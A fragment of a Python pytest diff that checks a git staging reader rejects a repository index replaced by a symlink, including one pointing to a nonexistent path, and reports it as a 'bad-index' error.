+    head = git_repo.commit_files({"a": "1\n"}, "A")
+    index = git_repo.git_dir / "index"
+    elsewhere = tmp_path / "elsewhere-index"
+    index.rename(elsewhere)
+    index.symlink_to(elsewhere)
+    for _ in range(2):
+        with pytest.raises(GitError) as raised:
+            read_staged(git_repo.path, anchor=Anchor(head, "head"))
+        assert raised.value.reason == "bad-index"
+        index.unlink()
+        index.symlink_to("/nonexistent")
